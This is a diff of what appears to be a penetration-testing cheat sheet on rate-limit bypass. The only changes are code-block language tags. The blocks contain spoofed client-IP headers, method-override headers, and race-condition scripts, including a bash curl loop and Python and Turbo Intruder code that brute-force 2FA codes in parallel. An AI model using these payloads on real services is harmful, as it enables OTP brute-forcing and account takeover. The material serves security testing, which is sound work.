@@ -40,19 +40,19 @@ Rate-limit bypass occurs when equivalent sensitive operations evade the intended
 <summary>IP-Identity Spoofing Headers</summary>
 
 {% code title="Add a new line per request: X-Forwarded-For: 8.8.8.8, then 8.8.8.9, etc. Automate with Burp Intruder on the last octet." overflow="wrap" %}
-```text
+```http
 X-Forwarded-For: 127.0.0.1
 ```
 {% endcode %}
 
 {% code title="Reverse proxies append; rightmost is usually the closest trusted hop. Test which index the backend buckets on." overflow="wrap" %}
-```text
+```http
 X-Forwarded-For: <ip1>, <ip2>, <ip3>
 ```
 {% endcode %}
 
 {% code title="Spray all of them in one request; the framework picks the first it recognizes." overflow="wrap" %}
-```text
+```http
 X-Real-IP: 1.3.3.7
 X-Originating-IP: 1.3.3.7
 X-Client-IP: 1.3.3.7
@@ -68,13 +68,13 @@ Forwarded: for=192.0.2.43;proto=https
 {% endcode %}
 
 {% code title="Effective against naive &#x27;first value = client&#x27; parsing on misconfigured trust chains." overflow="wrap" %}
-```text
+```http
 X-Forwarded-For: 127.0.0.1, <real-ip>
 ```
 {% endcode %}
 
 {% code title="Only works if the origin trusts the header without verifying it came from the real CDN edge — common in misconfigured self-hosted origins." overflow="wrap" %}
-```text
+```http
 X-Forwarded-Host: trusted.internal
 True-Client-IP: 1.3.3.7
 CF-Connecting-IP: 1.3.3.7
@@ -83,7 +83,7 @@ Fastly-Client-IP: 1.3.3.7
 {% endcode %}
 
 {% code title="All three resolve to 127.0.0.1 at the OS level but differ as strings. Combine with the IP/CIDR Calculator to mass-generate equivalents." overflow="wrap" %}
-```text
+```http
 X-Forwarded-For: 0x7f.0x0.0x0.0x1
 X-Forwarded-For: 2130706433
 X-Forwarded-For: 127.1
@@ -156,7 +156,7 @@ POST /api/reset  ->  PUT /api/reset / PATCH /api/reset / DELETE /api/reset
 {% endcode %}
 
 {% code title="Honored by Spring, Symfony, Rails, and many REST frameworks. Combine with the verb-switching trick above." overflow="wrap" %}
-```text
+```http
 X-HTTP-Method-Override: PUT
 X-Method-Override: DELETE
 X-HTTP-Method: PATCH
@@ -171,7 +171,7 @@ username=admin&username=admin2
 {% endcode %}
 
 {% code title="The endpoint must accept multiple body formats. multipart/form-data is the most commonly unguarded." overflow="wrap" %}
-```text
+```http
 Content-Type: application/json  ->  application/x-www-form-urlencoded  ->  multipart/form-data
 ```
 {% endcode %}
@@ -199,13 +199,13 @@ GET /api/data  vs  HEAD /api/data
 <summary>Race-Window Concurrency (Limit-Overrun)</summary>
 
 {% code title="Most effective against the FIRST request batch: e.g. a &#x27;5 OTP attempts&#x27; limit can leak 20+ tries if the increment isn&#x27;t atomic." overflow="wrap" %}
-```text
+```bash
 for i in $(seq 1 30); do curl -s -X POST https://target/api/2fa/verify -H 'Cookie: session=abc' -d "code=$(printf '%06d' $i)" & done; wait
 ```
 {% endcode %}
 
 {% code title="Pair with the Race Condition Lab to generate the script and analyze how many of the 50 actually succeeded." overflow="wrap" %}
-```text
+```python
 import asyncio, aiohttp
 async def f(s,c): 
   return await s.post(URL, data={'code':c}, cookies=CK)
@@ -224,7 +224,7 @@ asyncio.run(main())
 {% endcode %}
 
 {% code title="concurrentConnections matches the burst size; gate sync gives the tightest window for limit-overrun." overflow="wrap" %}
-```text
+```python
 def queueRequests(target, wordlists):
   engine = RequestEngine(endpoint=target.endpoint, concurrentConnections=30, requestsPerConnection=1, pipeline=False)
   for i in range(30):
